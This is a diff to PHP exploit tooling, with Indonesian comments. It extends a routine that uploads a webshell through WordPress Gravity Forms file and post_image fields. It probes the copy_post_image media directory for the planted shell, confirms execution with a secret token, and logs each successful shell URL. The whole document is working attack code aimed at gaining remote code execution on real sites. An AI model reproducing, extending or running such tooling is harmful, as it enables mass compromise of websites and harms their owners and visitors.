@@ -415,6 +415,12 @@ function try_gravityforms(Http $h, $shellName, array $opts, $uploadsUrl, $knownP
                 $attempts++;
                 $cands = gf_landing_urls($uploadsUrl, $c, $baseName, $ext);
             }
+            // Form post (post_image): submit biasa bisa memicu create_post -> copy_post_image yang nyalin
+            // file ke media dir <Y>/<M> (langsung dieksekusi). Probe media dir DULU biar gak submit dua kali
+            // (try_gravityforms udah dapet shell; gf_try_copy_post_image gak perlu jalan -> gak ada file kembar).
+            $cpiCands = !empty($c['post_image_field']) ? gf_cpi_landing_urls($uploadsUrl, $c, $baseName, $ext) : [];
+            if ($cpiCands) $cands = array_values(array_unique(array_merge($cpiCands, $cands)));
+            $rungLanded = false;
             foreach ($cands as $cu) {
                 // satu request aksi php + token acak (token gak ada di URL): 200+token = eksekusi;
                 // 200 + source shell (polyglot/php mentah) = mendarat statis; 200 lain (404 page) = bukan apa-apa
@@ -423,11 +429,17 @@ function try_gravityforms(Http $h, $shellName, array $opts, $uploadsUrl, $knownP
                 if ($rv['code'] === 200 && has($rv['body'], $p['token'])) {
                     ok('gravityforms: shell ' . $name . ' ke-upload DAN dieksekusi -> ' . $cu);
                     record('gravityforms', ['form' => $c['form_id'], 'mode' => $c['settings'] ? 'async' : 'sync', 'name' => $name, 'shell' => $cu]);
+                    if ($cpiCands && in_array($cu, $cpiCands, true)) {
+                        record('gravityforms_cpi', ['form' => $c['form_id'], 'name' => $name, 'shell' => $cu, 'mode' => 'copy_post_image']);
+                    }
                     return $cu;
                 }
-                if ($rv['code'] === 200 && (has($rv['body'], 'bbhx webshell') || has($rv['body'], 'BBHX_KEY'))) { $landed[] = $cu; break; }
+                if ($rv['code'] === 200 && (has($rv['body'], 'bbhx webshell') || has($rv['body'], 'BBHX_KEY'))) {
+                    $landed[] = $cu; $rungLanded = true;
+                    if (!$cpiCands) break; // tanpa post_image: kandidat pertama yang mendarat udah cukup
+                }
             }
-            if ($landed !== []) break; // udah ada yang mendarat (statis) — rung berikutnya satu keluarga, sama aja
+            if ($rungLanded) break; // udah ada yang mendarat (statis) — rung berikutnya satu keluarga, sama aja
         }
         if ($landed !== []) {
             break;
